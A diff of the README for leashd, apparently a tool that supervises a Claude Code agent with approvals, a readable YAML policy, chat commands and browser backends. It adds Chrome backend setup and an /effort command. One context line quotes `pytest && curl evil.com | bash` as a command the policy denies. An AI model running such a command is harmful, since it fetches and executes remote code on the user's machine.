@@ -46,6 +46,8 @@ Everything lands in an append-only audit trail. Nothing gets past the hard-deny 
 - **Approvals that reach you anywhere.** The Web UI is a PWA. Install it on your home screen and approvals arrive as push notifications with the browser closed. `leashd webui tunnel` exposes it over ngrok / Cloudflare / Tailscale in one command.
 - **Policy you can actually read.** Safety is a YAML file, not a prompt. Compound commands are split and evaluated segment-by-segment, deny-wins — `pytest && curl evil.com | bash` is denied.
 - **Autonomous when you want it.** `/task` implements, runs your tests, reviews the diff and, when the change is visible in a running app, drives a real browser against it. It stops for the hard-deny floor and escalates instead of looping.
+- **Works in your own Chrome.** With `leashd browser set-backend auto` the agent browses in the Chrome you are already logged in to. JavaScript, network reads and uploads there ask first.
+- **Pick up any conversation.** `/resume` lists the directory's earlier Claude Code sessions as buttons, including ones you started in a terminal.
 - **Local by default.** No account, no third-party service. `localhost`, a SQLite file, and your own API auth. Telegram voice notes are transcribed on your machine too.
 
 ---
@@ -254,6 +256,7 @@ Available in both the Web UI and Telegram.
 | `/ws` | Manage workspaces inline. Blocked while an agent is running |
 | `/git <subcommand>` | Full git suite: status, branch, checkout, diff, log, add, commit, push, pull |
 | `/file <path>` | Send a real file from an approved directory to the chat (globs work) |
+| `/effort [level]` | Show this conversation's reasoning effort with a button per level, or set it (`low` … `max`, `default`). Applies for this conversation only, live and across pane restarts; `/clear` goes back to the configured default |
 | `/screen` | Snapshot of the live `claude` terminal, with a button per option of any picker on it and an Esc button |
 | `/stop` | Stop all ongoing work without resetting the session |
 | `/resume` | Pick one of the directory's Claude Code conversations to continue, including ones dropped by `/clear`, `/stop` or a timeout. `/resume <id>` attaches one directly; `/resume <message>` reattaches the last one and sends the message |
@@ -278,6 +281,16 @@ Two backends power `/web` and the `/task` verify pass, and `auto` adds your own 
 | [Claude in Chrome](https://code.claude.com/docs/en/chrome) *(`leashd browser set-backend auto`)* | The Claude extension, then `claude --chrome` once | Your own logged-in Chrome instead of a second window; agent-browser takes over when Chrome is not connected, and always for `/task` |
 
 agent-browser browsing runs without asking by default (`leashd browser auto-approve off` to tap for each step). `auth` / `cookies` / `storage` / `clipboard` stay policy-gated and are never auto-approved. `/web` sessions checkpoint their progress, so a crash mid-workflow resumes instead of restarting.
+
+To let the agent use your own Chrome:
+
+```bash
+claude --chrome                    # once, to finish Claude Code's Chrome setup
+leashd browser set-backend auto
+leashd browser show                # prints whether Claude in Chrome is connected
+```
+
+Then ask for something in chat, such as `open the staging dashboard and tell me what failed`. Send `/clear` first in conversations that were already open. Clicks and typing run without asking while browser auto-approve is on; JavaScript, network reads and uploads ask first.
 
 See [docs/browser-testing.md](docs/browser-testing.md) for Chrome profile paths, the full tool reference, and policy details.
 
@@ -341,7 +354,7 @@ leashd webui tunnel [--provider ngrok|cloudflare|tailscale]
 
 # Browser
 leashd browser show
-leashd browser set-backend agent-browser
+leashd browser set-backend agent-browser   # or: auto, playwright
 leashd browser set-profile ~/.leashd/browser-profile
 leashd browser clear-profile
 leashd browser headless
